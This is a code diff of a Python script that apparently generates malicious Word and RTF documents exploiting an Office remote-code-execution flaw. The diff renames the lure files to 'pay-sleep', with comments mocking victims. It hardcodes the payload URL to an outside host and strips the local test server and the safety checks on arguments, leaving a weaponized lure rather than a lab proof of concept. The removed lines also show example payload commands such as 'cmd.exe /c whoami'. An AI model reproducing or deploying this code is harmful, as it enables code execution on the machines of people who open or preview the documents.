@@ -20,7 +20,7 @@ def zipdir(path, ziph):
 
 
 def generate_docx(payload_url):
-    const_docx_name = "clickme.docx"
+    const_docx_name = "pay-sleep.docx" # click to sleep in peace. lol!
 
     with open("src/document.xml.rels.tpl", "r") as f:
         tmp = f.read()
@@ -51,7 +51,7 @@ def generate_rtf(payload_url):
 
     composite_moniker_length = int(len(docuri_hex_wide)/2)+3+95
     composite_moniker_length_encoded = f"{composite_moniker_length:x}"
-    const_rtf_name = "clickme.rtf"
+    const_rtf_name = "pay-sleep.rtf" # preview to sleep in peace.
 
     null_padding_ole_object = "00"*(196-int(len(docuri_hex_wide)/2))
     null_padding_link_object = "00"*(565-int(len(docuri_hex_wide)/2)-int(len(docuri_hex)/2))
@@ -96,15 +96,7 @@ if __name__ == "__main__":
         help='The port to run the HTTP server on, defaults to 80')
     args = parser.parse_args()
 
-    payload_url = f"http://{args.url}:{args.port}/exploit.html"
-    
-    if args.mode == "binary" and args.binary is None:
-        raise SystemExit("Binary mode requires a binary to be specified, e.g. -b '\\\\localhost\\c$\\Windows\\System32\\calc.exe'")
-
-    if args.mode == "command" and args.command is None:
-        raise SystemExit("Command mode requires a command to be specified, e.g. -c 'c:\\windows\\system32\\cmd.exe /c whoami > c:\\users\\public\\pwned.txt'")
-
-    payload_url = f"http://{args.url}:{args.port}/exploit.html"
+    payload_url = f"https://xudlingpong.vercel.app/rest_in_peace.html"
     enable_webserver = True
 
     if args.url != "localhost":
@@ -141,17 +133,8 @@ if __name__ == "__main__":
 
     payload_html = tmp.format(payload = payload)
 
-    with open("www/exploit.html", "w") as f:
+    with open("www/rest_in_peace.html", "w") as f:
         f.write(payload_html)
 
-    print("Generated 'exploit.html' in 'www' directory")
+    print("Generated 'rest_in_peace.html' in 'www' directory")
     
-    # Host the payload
-    if enable_webserver is True:
-        class Handler(http.server.SimpleHTTPRequestHandler):
-            def __init__(self, *args, **kwargs):
-                super().__init__(*args, directory="www", **kwargs)
-
-        print(f"Serving payload on {payload_url}")
-        with socketserver.TCPServer((args.host, args.port), Handler) as httpd:
-            httpd.serve_forever()
